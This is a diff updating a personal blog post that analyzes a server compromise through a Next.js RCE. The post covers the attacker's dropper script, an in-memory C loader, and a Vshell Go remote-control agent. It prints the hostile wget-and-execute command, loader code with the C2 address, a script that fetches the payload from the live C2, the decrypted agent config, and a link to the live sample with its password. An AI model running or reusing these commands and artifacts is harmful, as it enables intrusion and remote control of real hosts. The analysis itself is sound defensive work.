@@ -1,10 +1,10 @@
 ---
-title: "The Reverse Engineering Journey: Analyzing a Server Compromise via RCE from CVE-2025-66478 and CVE-2025-55182"
+title: "Reverse Engineering a C2 Compromise Triggered by CVE-2025-66478 and CVE-2025-55182"
 published: 2025-12-06T15:53:00.000Z
-updated: 2026-01-05T03:15:53.000Z
-description: "A detailed technical analysis of a server hack exploiting the CVE-2025-55182 RCE vulnerability in Next.js via Umami. This post covers reverse engineering of the loader and Golang botnet payload, examining its C2 communication, data exfiltration via Aliyun OSS, and modular attack capabilities like InjectRun and PluginRun."
+updated: 2026-12-05T04:46:45.000Z
+description: "Starting from a Umami/Next.js RCE intrusion incident, this post analyzes the dropper script, in-memory loader, and the configuration, communication, and remote control capabilities of a Golang C2 payload."
 image: ""
-tags: ["Cybersecurity", "Reverse Engineering", "CVE", "RCE"]
+tags: ["Cybersecurity", "Reverse Engineering", "CVE", "RCE", "Vshell"]
 category: "Ops"
 categories: ["Ops", "Cybersecurity"]
 draft: false
@@ -12,20 +12,23 @@ lang: "en_US"
 ---
 
 # Background
-
-It was Saturday evening, and I was resting when Alibaba Cloud suddenly called, saying the server might have been hacked by intruders. I logged into the Alibaba Cloud console to check:
+While resting on a Saturday evening, I suddenly received a phone call from Alibaba Cloud warning me that my server might have been compromised. I logged into the Alibaba Cloud console to take a look:
 ![1.png](./images/2025/12/1385012706.png)
 
-What I had been worrying about finally happened. The recently disclosed CVE-2025-55182 vulnerability is exploitable for RCE (Remote Code Execution). The Umami analytics tool running on my server used a vulnerable version of Next.JS. Earlier in the morning, I had manually updated my Umami, but it seems the official patch had not been released yet. The server alert originated from the umami container, which executed a remote shell script.
-~~As a CTFer, it's hard to resist analyzing a sample delivered right to your doorstep, right?~~
+What I had been worried about actually happened. Both the Alibaba Cloud alerts and the container logs pointed to the container image running Umami, where a remote shell script had been executed. Given the recently disclosed Next.js RCE vulnerabilities, the entry point was most likely an RCE related to `CVE-2025-55182` / `CVE-2025-66478`.
+
+~~As a CTFer, it would be a waste not to analyze a sample delivered straight to my doorstep (~~
 
 # Analysis
-## The Script
-The warning from Alibaba Cloud showed the execution of a shell script:
+## The Dropper Script
+From the Alibaba Cloud alert, we can see the following shell command was executed:
 ```shell
-/bin/sh -c wget https://sup001.oss-cn-hongkong.aliyuncs.com/123/python1.sh && chmod 777 python1.sh && ./python1.sh
+/bin/sh -c wget [https://sup001.oss-cn-hongkong.aliyuncs.com/123/python1.sh](https://sup001.oss-cn-hongkong.aliyuncs.com/123/python1.sh) && chmod 777 python1.sh && ./python1.sh
+
 ```
-I tried to manually download that `python1.sh`:
+
+I manually downloaded `python1.sh` to inspect it:
+
 ```shell
 export PATH=$PATH:/bin:/usr/bin:/sbin:/usr/local/bin:/usr/sbin
 mkdir -p /tmp
@@ -60,12 +63,15 @@ fi
 chmod +x $v
 (nohup $(pwd)/$v > /dev/null 2>&1 &) || (nohup ./$v > /dev/null 2>&1 &) || (nohup /usr/bin/$v > /dev/null 2>&1 &) || (nohup /usr/libexec/$v > /dev/null 2>&1 &) || (nohup /usr/local/bin/$v > /dev/null 2>&1 &) || (nohup /tmp/$v > /dev/null 2>&1 &)
 #
+
 ```
-I found that it downloads the corresponding ELF file based on the CPU architecture.
+
+The script downloads the corresponding ELF binary based on the host's CPU architecture.
 
 ## The Loader
-I attempted to manually download the binary for the amd64 architecture specified in the script above and opened it with IDA Pro:
-![2.png](./images/2025/12/2312469940.png)
+
+I manually downloaded the `amd64` binary referenced in the script and opened it in IDA Pro:
+
 
 ```c
 int __fastcall main(int argc, const char **argv, const char **envp)
@@ -142,32 +148,42 @@ int __fastcall main(int argc, const char **argv, const char **envp)
   }
   return 0;
 }
+
 ```
-Analysis revealed several key malicious operations:
-1. `v7 = syscall(319LL, "a", 0LL);`: `319` corresponds to the `memfd_create` system call on Linux x64, used to create an anonymous file in memory. Subsequently, it downloads a Payload from the target server and loads it into this memory region for execution. This is a Fileless Malware, which does not store the payload on the disk but loads it directly into memory.
-2. `*v9++ ^= 0x99u;`: Decrypts the downloaded Payload by XOR-ing each byte with `0x99`, likely to evade firewall detection.
-3. `argva[0] = "[kworker/0:2]";`: Disguises the process as a kernel `kworker` process.
 
-Other operations:
-1. Checks for the existence of the log file `/tmp/log_de.log` to determine if the server has already been compromised. If so, it exits immediately.
-2. If connecting to the C2 server fails, it retries every 10 seconds to connect and load the Payload.
+The loader's main workflow consists of four steps:
 
-The C2 server IP `119.45.243.154` is evident from the reversed code, but the port wasn't immediately obvious. Let's analyze the port setting code:
+1. `v7 = syscall(319LL, "a", 0LL);` — `319` is the `memfd_create` syscall on Linux x86-64. The loader writes the received Go payload into an anonymous in-memory file named `a` and executes it directly, leaving no trace of the actual payload on disk.
+2. `*v9++ ^= 0x99u;` — XORs the downloaded data byte-by-byte with `0x99`, likely to evade basic plaintext ELF signature detection or firewalls.
+3. `argva[0] = "[kworker/0:2]";` — Masquerades the user-space process's `argv[0]` as a kernel worker thread name.
+4. `setenv("CWD", resolved, 1);` — Preserves the loader's real path in an environment variable, which is later used for self-deletion and similar logic.
+
+Upon startup, the program first checks if `/tmp/log_de.log` exists and exits immediately if it does. If the connection fails, it retries every 10 seconds. Once connected, it enters a `recv -> XOR -> write(memfd)` loop until the C2 closes the connection, then executes the in-memory payload via `fexecve`.
+
+From the decompiled code above, the C2 server IP is clearly `119.45.243.154`, though the port isn't immediately obvious. Let's analyze the line that sets the port:
+
 ```c
 *(_QWORD *)&addr.sa_family = 4213178370LL;
-```
-Here, `4213178370LL` (DEC) = `0xFB200002` (HEX). Since it's a QWORD (64-bit value), the actual value is `0x00000000FB200002`. Due to little-endian byte order, the bytes stored in memory would be `02 00 20 FB 00 00 00 00`.
-The typical memory layout for `sockaddr` is:
-* offset 0–1: `sa_family` (2 bytes)
-* offset 2–15: `sa_data` (14 bytes)
 
-Thus, the assignment above does the following:
-1. offset 0: Low byte of `sa_family` = `0x02`
-2. offset 1: High byte of `sa_family` = `0x00`
-3. offset 2: `sa_data[0]` = `0x20`
-4. offset 3: `sa_data[1]` = `0xFB`
-5. offset 4..7: `sa_data[2..5]` = `0x00 0x00 0x00 0x00`
-Here, `sa_data[0..1]` represents the port, and `sa_data[2..5]` represents the IP address. Since network byte order is big-endian, the actual port is `0x20FB`, which is `8443`. The IP address assignment is found later:
+```
+
+Here, `4213178370LL` (DEC) = `0xFB200002` (HEX). Because it is a `QWORD` (64-bit value), the full value is `0x00000000FB200002`. Due to little-endian byte order, it is stored in memory as `02 00 20 FB 00 00 00 00`.
+
+The memory layout of `sockaddr` is typically:
+
+* Offset 0–1: `sa_family` (2 bytes)
+* Offset 2–15: `sa_data` (14 bytes)
+
+Therefore, this assignment sets:
+
+1. Offset 0: Low byte of `sa_family` = `0x02`
+2. Offset 1: High byte of `sa_family` = `0x00`
+3. Offset 2: `sa_data[0]` = `0x20`
+4. Offset 3: `sa_data[1]` = `0xFB`
+5. Offset 4..7: `sa_data[2..5]` = `0x00 0x00 0x00 0x00`
+
+Here, `sa_data[0..1]` represents the port and `sa_data[2..5]` represents the IP. Since network byte order is big-endian, the actual port is `0x20FB`, which is `8443`. Further down, we can also see where the IP is assigned:
+
 ```c
 v3 = gethostbyname(name);
 if ( v3 )
@@ -175,9 +191,11 @@ if ( v3 )
 else
   v4 = inet_addr(name);
 *(_DWORD *)&addr.sa_data[2] = v4;
+
 ```
 
-I wrote a Python script to connect to the server based on the loader's logic and attempt to download the Payload into an ELF file:
+I wrote a Python script to mimic the loader's handshake logic, connect to the server, and dump the decoded payload to an ELF file:
+
 ```python
 import socket
 import time
@@ -192,7 +210,7 @@ def xor_decode(data):
     return bytes([b ^ 0x99 for b in data])
 
 def main():
-    # Delete old file
+    # Remove old file if it exists
     if os.path.exists(OUTPUT_FILE):
         os.remove(OUTPUT_FILE)
 
@@ -233,26 +251,33 @@ def main():
 
 if __name__ == "__main__":
     main()
+
 ```
-Running it yielded an ELF file, `payload.elf`.
+
+Running this script yielded the ELF binary `payload.elf`.
 
 ## Payload.elf
-First, I uploaded it to Weibu Cloud Sandbox for detection, which confirmed it was a Trojan:
-![3.png](./images/2025/12/1828954068.png)
 
-However, the sandbox didn't detect highly dangerous behaviors. I consulted a senior in reverse engineering, who analyzed the sample and determined it was written in Go. I used GoReSym to export the symbol table and loaded it into IDA Pro:
+First, I uploaded it to ThreatBook Cloud Sandbox (微步云沙箱), which confirmed it is indeed a Trojan:
+
+
+However, the sandbox didn't flag any high-risk behaviors. I asked a senior teammate specializing in reverse engineering to take a look, and they identified it as a Golang binary. I used `GoReSym` to extract the symbol table and prepared to load it into IDA Pro:
+
 ```cmd
 \GoReSym.exe payload.elf > symbols.json
+
 ```
-I had an AI write an IDA Pro script to import the symbol table:
+
+I then had AI write an IDA Pro script to import the symbol table:
+
 ```python
 import json
 import idc
 import idaapi
 import idautils
 
-# ⚠️ Modify this: Path to your generated symbols.json file
-json_path = r"D:\\Desktop\\symbols.json"
+# ⚠️ Modify this: point to the symbols.json file you just generated
+json_path = r"D:\\Desktop\\symbols.json" 
 
 def restore_symbols():
     print("[-] Loading symbols from JSON...")
@@ -263,132 +288,183 @@ def restore_symbols():
         print(f"[!] Error opening file: {e}")
         return
 
-    # 1. Restore User Functions
+    # 1. Restore UserFunctions
     count = 0
     for func in data.get('UserFunctions', []):
         start_addr = func['Start']
+        # The JSON contains obfuscated names like shK3zqV.O86rtPRpp
+        # We mainly care about the FullName
         full_name = func['FullName']
-
-        # Clean up characters IDA doesn't like
+        
+        # Sanitize characters that IDA doesn't like in names
         safe_name = full_name.replace("(", "_").replace(")", "_").replace("*", "ptr_").replace("/", "_")
-
+        
         # Attempt to rename
         if idc.set_name(start_addr, safe_name, idc.SN_NOWARN | idc.SN_NOCHECK) == 1:
-            # Optionally, if renaming succeeds, try to re-analyze as code
+            # Optional: if renaming succeeds, ask IDA to re-analyze the address as code
             idc.create_insn(start_addr)
             idc.add_func(start_addr)
             count += 1
-
+            
     print(f"[+] Successfully renamed {count} functions.")
 
 if __name__ == "__main__":
     restore_symbols()
+
 ```
-In IDA, I used `File` -> `Script file` to run the script and import the symbol table. Simultaneously, I provided the symbol table to an AI for analysis, which identified functions related to OSS bucket operations:
-* `(*Config).GetAccessKeyID` / `GetAccessKeySecret` / `GetSecurityToken` -> **Steals or uses cloud credentials**.
-* `Bucket.PutObjectFromFile` -> **Uploads files** (very likely exfiltrating data from your server to the attacker's OSS Bucket).
-* `Bucket.DoPutObject` -> Executes the upload operation.
-* `(*Config).LimitUploadSpeed` / `LimitDownloadSpeed` -> Limits bandwidth usage to avoid detection of abnormal network activity.
 
-| Obfuscated Package Name | Real Package / Functional Guess | Evidence (Artifacts) | Behavior Description |
-| :--- | :--- | :--- | :--- |
-| **`ojQuzc_T`** | **Aliyun OSS SDK** | `PutObjectFromFile`, `GetAccessKeySecret` | Connects to Aliyun OSS, uploads/downloads files, steals credentials. |
-| **`l2FdnE6`** | **`os/exec` (Command Execution)** | `(*Ps1Jpr8w8).Start`, `StdinPipe`, `Output` | **Executes system commands**. It calls Linux shell commands. |
-| **`qzjJr5PCHfoj`** | **`os` / Filesystem Operations** | `Readdir`, `Chown`, `Truncate`, `SyscallConn` | Traverses directories, modifies file permissions, reads/writes files. |
-| **`PqV1YDIP`** | **`godbus/dbus` (D-Bus)** | `(*Conn).BusObject`, `(*Conn).Eavesdrop` | Connects to Linux D-Bus. Possibly for **privilege escalation**, monitoring system events, or interacting with `systemd`. |
-| **`c376cVel0vv`** | **`math/rand`** | `NormFloat64`, `Shuffle`, `Int63` | Generates random numbers. Often used for generating communication keys or randomness in mining algorithms. |
-| **`r_zJbsaQ`** | **`net` (Low-level Networking)** | `DialContext`, `Listen`, `Accept`, `SetKeepAlive` | Establishes TCP/UDP connections, possibly for C2 communication or as a backdoor listening on a port. |
-| **`J9ItGl7U`** | **`net/http2`** | `http2ErrCode`, `WriteHeaders`, `WriteData` | Uses HTTP/2 protocol for communication (likely to hide C2 traffic). |
-| **`Otkxde`** | **ECC Cryptography Library** | `ScalarMult`, `Double`, `SetGenerator` | Elliptic curve encryption. Possibly for encrypting C2 communication or as an encryption module for **ransomware**. |
+In IDA, go to `File` → `Script file` and select the script above to import the symbols. Upon inspection, this ELF is a statically linked Go binary with its ELF symbol table stripped, though it retains the Go `pclntab`. The sample's SHA-256 hash is:
 
-We can infer some possible program logic:
+```text
+4b08bfa1aaa1ed30ce6702cb05eb005b5559aa885fb05e551be759201b6fc0bb
 
-1.  **Persistence & Control (D-Bus & Net):**
-    *   It attempts to connect via D-Bus using the `PqV1YDIP` package, which is less common in server malware. It might be trying to hijack system services or monitor administrator activity.
-    *   It listens on ports or establishes reverse connections via `r_zJbsaQ`.
+```
 
-2.  **Data Exfiltration (Aliyun OSS):**
-    *   It doesn't send data back to a typical C2 server IP but uses Aliyun OSS as a "transit point." This is a clever tactic because traffic to Aliyun is often considered whitelisted by firewalls and harder to detect.
+GoReSym only recovered a subset of function names; the full `pclntab` contains roughly 9,626 functions. Package and function names are clearly obfuscated (similar to `garble`), but the Go type fields, strings, and call graphs are still sufficient to reconstruct its primary behavior.
 
-3.  **Command Execution (os/exec):**
-    *   It has full shell execution capabilities (`l2FdnE6`), allowing it to execute arbitrary commands, download scripts, and modify file permissions.
+Below are the reverse engineering findings assisted by AI:
 
-4.  **Possible Ransomware or Cryptominer Features:**
-    *   Numerous mathematical operation libraries (`Otkxde`, `HfBi9x4DOLl`, etc., contain many `Mul`, `Add`, `Square`, `Invert`) suggest it is **computationally intensive**.
-    *   If it's **ransomware**: These math libraries are used to generate keys for encrypting files.
-    *   If it's a **cryptocurrency miner**: These libraries are used to calculate hashes. Combined with its use of `Shuffle` and `NormFloat64` from `math/rand`, this aligns with features of some mining algorithms (like RandomX).
+### Program Identity
 
-Further analysis led to a function named `UXTgUQ_stlzy_RraJUM`:
-![4.png](./images/2025/12/3232390812.png)
+During the handshake, the Go payload sends the full version string `4.9.3`, with core protocol version `4.9`. Its configuration fields, command names, version checks, and communication protocol all match the **Vshell 4.9.3 series Linux Agent**.
 
-I had an AI analyze it and the conclusion was:
+### Embedded Configuration
 
-This is a very typical **C2 (Command & Control) instruction dispatcher function written in Golang**.
+The Agent's C2 configuration is not stored in plaintext. Around virtual address `0x8c6339`, the binary reserves an ~20 KiB configuration block. The first 16 bytes serve as both the AES key and IV, while the remainder is decrypted using AES-128-CBC with NUL padding. The decrypted configuration is:
 
-Combined with the context of the "Linux loader" mentioned earlier, this function belongs to the **core Trojan (Bot)** that was downloaded and executed by that loader.
+```json
+{
+  "server": "119.45.243.154:8443",
+  "type": "tcp",
+  "vkey": "qwe123qwe123",
+  "proxy": "",
+  "salt": "qwe123qwe123",
+  "l": false,
+  "e": false,
+  "d": 30,
+  "h": 10
+}
 
-### 1. Overview and Location
-* **Function**: **Instruction Dispatcher (Command Dispatcher)**. This is part of the main loop logic of the Trojan, responsible for receiving command strings from the C2 server, parsing them, and executing corresponding malicious functions.
-* **Security Mechanism**: The function begins with an authentication check `if ( v18 == a2 && (unsigned __int8)sub_4035C0() )`. If validation fails, it returns `"401 Not Auth"`, indicating that this Trojan has some anti-scanning or session authentication mechanisms.
+```
 
-### 2. Detailed Reverse Engineering of the Instruction Set
-The code uses `switch ( a4 )` to determine the length of the command string and then checks its specific content. There are numerous hardcoded strings and Hex values here:
+Cross-referencing with residual field names in the Go types confirms:
 
-#### **Case 1 (Single-character commands - Basic Control)**
-These are likely remnants of an early version or shorthand commands designed to reduce traffic:
-* **`I`**: Calls `os_rename`. Function: **Renames a file**.
-* **`E`**: Calls `os_removeAll`. Function: **Deletes files/cleans traces**.
-* **`J`**: Returns "0" or unknown. Possibly used for heartbeat detection or status queries.
-* **`Z`**: Returns `"mysql_close\t1"`. Function: **Database-related**. It's inferred that this Trojan includes a MySQL brute-force or connection module, and this command closes the connection.
-* **`H`**: Possibly gets host information (Host Info).
-* **Other single letters (A-Y)**: Call different sub-functions (like `sub_7CAF40`), typically corresponding to: enabling proxies, executing shell commands, obtaining system load, etc.
+* `type: "tcp"`: Configured for TCP reverse connection mode.
+* `proxy: ""`: No outbound proxy configured; connects directly to the C2.
+* `h: 10`: Heartbeat interval of ~10 seconds.
+* `d: 30`: Disconnect/connection timeout of ~30 seconds.
+* `l: false`: Listen mode is disabled.
+* `e: false`: Corresponds to the `Ebpf` field, though no active eBPF implementation was found.
+* Both `vkey` and `salt` use weak default values, further suggesting this binary was likely generated from a publicly leaked cracked version or a mass-deployment builder.
 
-#### **Case 4 (Four-character commands)**
-* Hex: `1414092869` -> Little Endian: `0x54495845` -> **"EXIT"**
-* **Function**: Terminates the Trojan process.
+### Dependency Package Mapping
 
-#### **Case 8 (Eight-character commands - Core Functions)**
-This is the most critical part, exposing the Trojan's core capabilities:
-1.  **`Download`**
-    *   Hex: `0x64616F6C6E776F44LL` -> **"Download"**
-    *   **Function**: Downloader functionality. Downloads files from a specified URL.
-    *   **Code Logic**: If `a11` (callback function or interface) exists, it calls it to process the download result.
-2.  **`LocalRun`**
-    *   Hex: `0x6E75526C61636F4CLL` -> **"LocalRun"**
-    *   **Function**: **Local execution**. Likely executes a local shell script or binary file.
+The obfuscated package names and control flows map to the following components:
 
-#### **Case 9 (Nine-character commands - Advanced Attacks)**
-1.  **`InjectRun`**
-    *   Hex: `0x75527463656A6E49LL` + `'n'` -> **"InjectRun"**
-    *   **Function**: **Memory injection execution**. This is an advanced feature, used in conjunction with `memfd_create` seen earlier. It typically refers to injecting a payload into another process or running it directly in memory without touching the disk.
-2.  **`PluginRun`**
-    *   Hex: `0x75526E6967756C50LL` + `'n'` -> **"PluginRun"**
-    *   **Function**: **Plugin execution**. This indicates that the Trojan is **modular** and can dynamically load `.so` or Go `plugin` modules to extend functionality (such as cryptocurrency mining, DDoS attacks, port scanning, etc.).
+| Obfuscated Package | Actual Dependency | Capability / Significance |
+| --- | --- | --- |
+| `ojQuzc_T` | Aliyun OSS Go SDK | Supports OSS upload, download, and object storage relaying |
+| `l2FdnE6` | `os/exec` | Spawns processes and executes system commands |
+| `qzjJr5PCHfoj` | `os` / Filesystem | Directory traversal, file R/W, permission and timestamp modification |
+| `PqV1YDIP` | `godbus/dbus` | Invokes desktop portal screenshot interfaces |
+| `r_zJbsaQ` | `net` | TCP/UDP connections, listening, and port forwarding |
+| `J9ItGl7U` | `net/http` & HTTP/2 | Provides the HTTP stack and serves as a dependency for the OSS SDK |
+| `c376cVel0vv` | `math/rand` | Go standard random number library |
+| `Otkxde` | `crypto/elliptic` | Dependency for TLS, certificates, and standard public-key cryptography |
+| `R9HKQ1C6` | `kardianos/service` | Supports service installation on systemd, Upstart, OpenRC, SysV, etc. |
 
-### 3. Response Construction Logic
-After the `switch` block, there is a complex string concatenation logic:
-* `*(_WORD *)v71 = 15917` -> ASCII for `|` and `}`? Or specific delimiters.
-* `*(_BYTE *)(v80 + v79 + 2) = 45` -> ASCII for `-`.
-* **Conclusion**: The Trojan wraps the command execution result (like "OK", "Error", or specific data) with specific delimiters (e.g., `|<result>-`) before sending it back to the C2.
+### Remote Control Capabilities
 
-### 4. Summary and Profile
+The command dispatcher is located at `UXTgUQ_stlzy_RraJUM`. It routes execution to different handlers based on the command string's length and content:
 
-Combined with the previous code (the Loader), we can create a complete profile for this Trojan:
+| Command | Functionality |
+| --- | --- |
+| `A` / `B` | Retrieve current directory, system info, and file listings |
+| `C` / `F` / `U` | Read or stream-read files |
+| `D` / `Upload` | Write local files (upload from C2 to victim host) |
+| `Download` | Open local files, seek, and send back to C2 (download from victim host) |
+| `E` | Delete files or directories |
+| `H` | Copy files |
+| `I` | Rename or move files |
+| `J` | Create directories |
+| `K` | Modify file timestamps |
+| `M` | Execute `/bin/sh -c <command>` and return output |
+| `S` | Take a screenshot, encode as JPEG, and send back |
+| `VI` / `VR` | Install or uninstall system services |
+| `OSS` | Initialize Alibaba Cloud OSS client and bucket |
+| `DSELF` | Self-delete the current sample |
+| `EXIT` | Terminate the current session control loop |
+| `LocalRun` | Local process/command execution branch |
+| `InjectRun` | Advanced execution branch; static call graph includes argument parsing and subsequent dispatching |
+| `PluginRun` | Plugin execution; code references `/proc/%d/fd/%d`, `LD_PRELOAD`, and `LD_PARAMS` |
 
-* **Family Speculation**: This naming style (**InjectRun / PluginRun / LocalRun**), combined with being written in Go and supporting modular plugins, strongly resembles the **Spark** botnet or a variant (like a modified version of the **Sliver** C2, but it's more akin to a custom-built blackhat bot). It could also be a variant of the **Sysrv-hello** mining worm (which often mixes Go and exploits).
-* **Attack Chain**:
-    1.  **Loader**: The earlier C code, responsible for environment detection, persistence, and downloading the Bot in memory.
-    2.  **Bot (this code)**: This Go program, resident in memory.
-    3.  **Modules**: Dynamically delivers mining modules (like XMRig) or DDoS attack modules via `PluginRun`.
-    4.  **Lateral Movement**: The `mysql_close` hint suggests it has password-scanning capabilities and infects other machines on the internal network via `InjectRun`.
+The interactive terminal module allocates a PTY, attempting `/bin/zsh`, `/bin/bash`, `/bin/busybox`, and `/bin/sh` in order, while setting:
 
-# Conclusion
-Honestly, I felt there wasn't much more meaningful analysis to be done. The logic essentially confirms it's a typical Botnet. The discovered IP has a 99% probability of being a compromised zombie machine, so investigating it seems pointless.
-The main takeaway is to summarize lessons learned on preventing such incidents. For small-scale personal websites like mine, when a CVE is disclosed, it's best to immediately disable all related services. Wait for a confirmed patched version to be released, then update and re-enable the services.
+```shell
+TERM=xterm
+HISTFILE=/tmp/.del
 
-----
-**Sample Download:**
+```
+
+Inline file reads/writes in the file manager have a ~30 MiB cap; larger files are transferred via the `Upload`/`Download` streaming channels.
+
+### Screenshots & Plugin Loading
+
+Screenshots are captured via the desktop portal. The program invokes:
+
+```text
+org.freedesktop.portal.Desktop
+org.freedesktop.portal.Screenshot.Screenshot
+
+```
+
+It also includes an X11 fallback path. `PqV1YDIP` corresponds to this desktop portal screenshot workflow.
+
+`PluginRun` constructs a `/proc/<pid>/fd/<fd>` path, writes the payload to it, sets `LD_PRELOAD` and `LD_PARAMS`, and loads the plugin via the dynamic linker—providing shared-library plugin capabilities.
+
+### Communication & Transport
+
+The current configuration uses a raw TCP reverse connection with custom length-prefixed framing, version verification, and `vkey` authentication. The active TCP path is not wrapped in additional TLS. While the binary also links HTTP, HTTP/2, TLS, and SOCKS5 components to support alternative transport and proxy modes, this specific instance is configured strictly for TCP.
+
+Static analysis of notable branches reveals:
+
+* `Z` returns the static string `mysql_close\t1`; there is no corresponding database connection or scanning module in the call graph.
+* The OSS SDK provides upload, download, and object storage relaying; actual usage would need to be verified via OSS access logs and cloud audit trails.
+* `InjectRun` corresponds to an advanced execution branch, containing integer parsing and subsequent execution dispatching in the static call graph.
+* `crypto/elliptic`, big integers, and random libraries are standard dependencies for Go's TLS, certificate, and crypto stacks.
+* The payload's standalone modules cover terminal, file management, screenshots, service persistence, and plugins.
+* `119.45.243.154` is the configured C2/Teamserver address—likely an attacker-controlled VPS, relay node, or C2 entry point.
+
+The command dispatcher is located at `0x7cc5c0`:
+
+The entry point first validates the message structure and session state, then branches based on command string length. Following the call chain shows: `J` calls `os.MkdirAll` to create directories; `H` enters the file copy routine; `I` invokes rename; and `E` deletes target files or directories.
+
+The `Z` branch returns the static string `mysql_close\t1`. In the call graph, it is purely a static string response, likely a placeholder branch.
+
+### Reconstructed Attack Chain
+
+1. The attacker exploits the Next.js RCE in the Umami container to execute an initial shell command.
+2. The shell downloads `python1.sh` from `sup001.oss-cn-hongkong.aliyuncs.com`.
+3. The script checks `uname -m` and downloads the architecture-matching stage from the C2.
+4. The C loader connects to `119.45.243.154:8443`, receives the XOR `0x99`-encoded Go payload, writes it to a `memfd`, and executes it directly in memory.
+5. The Go Agent decrypts its embedded configuration, establishes a TCP connection to the C2, and authenticates the session using `vkey`.
+6. The operator can then issue commands for interactive shells, file management, screenshots, service persistence, proxying, or plugin execution.
+
+The loader itself handles singleton checks, downloading, and in-memory execution; system service installation is triggered separately via the Go Agent's `VI` command.
+
+# Summary
+
+The final profile generated by AI is:
+
+> An obfuscated Vshell 4.9.3 series Linux Agent featuring interactive PTY, command execution, file management and transfer, screenshots, service installation/uninstallation, self-deletion, proxying, and `LD_PRELOAD` plugin loading capabilities. It is currently configured for direct TCP connection to `119.45.243.154:8443`, with an ~10s heartbeat, ~30s disconnect threshold, and weak default `vkey` and `salt` values. There is no sufficient evidence of built-in MySQL brute-forcing, cryptomining, DDoS, or ransomware modules.
+
+For self-hosted personal services, the safest response when a high-risk CVE drops is to immediately disable the exposed entry point, patch/upgrade, and rotate credentials before bringing it back online. If an unknown sample has already executed, consider preserving memory, process, and environment artifacts first (*to feed to AI for analysis*), then wipe the container/server—and reinstall the OS if necessary.
+
+---
+
+Sample Download:
+
 * [Payload.zip](https://drive.iyoroy.cn/Misc/%E8%AE%B0%E4%B8%80%E6%AC%A1%E6%9C%8D%E5%8A%A1%E5%99%A8%E8%A2%AB%E6%8C%82RCE%E7%9A%84%E9%80%86%E5%90%91%E5%88%86%E6%9E%90%E7%BB%8F%E5%8E%86/Payload.zip)
 
-**Note: This sample is unprocessed. Do not run it directly without proper security measures!**
+**Note: This sample is completely live and unmodified. Do NOT run it without proper isolation and security precautions!**
 Password: `20251206`
